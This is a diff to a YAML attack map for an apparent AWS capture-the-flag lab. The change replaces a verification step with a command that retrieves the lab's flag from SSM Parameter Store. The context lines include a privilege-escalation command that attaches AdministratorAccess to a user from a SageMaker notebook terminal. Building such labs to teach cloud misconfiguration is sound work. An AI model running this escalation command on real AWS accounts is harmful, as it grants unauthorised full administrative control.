@@ -89,7 +89,7 @@ attackMap:
         - description: "Grant AdministratorAccess to the starting user from the notebook terminal"
           command: "aws iam attach-user-policy --user-name pl-prod-sagemaker-004-to-admin-starting-user --policy-arn arn:aws:iam::aws:policy/AdministratorAccess"
         - description: "Verify administrative access by listing IAM users (run from original terminal after propagation)"
-          command: "aws iam list-users --max-items 3 --output table"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/sagemaker-004-to-admin --query 'Parameter.Value' --output text"
 
     - from: target-role
       to: ctf-flag
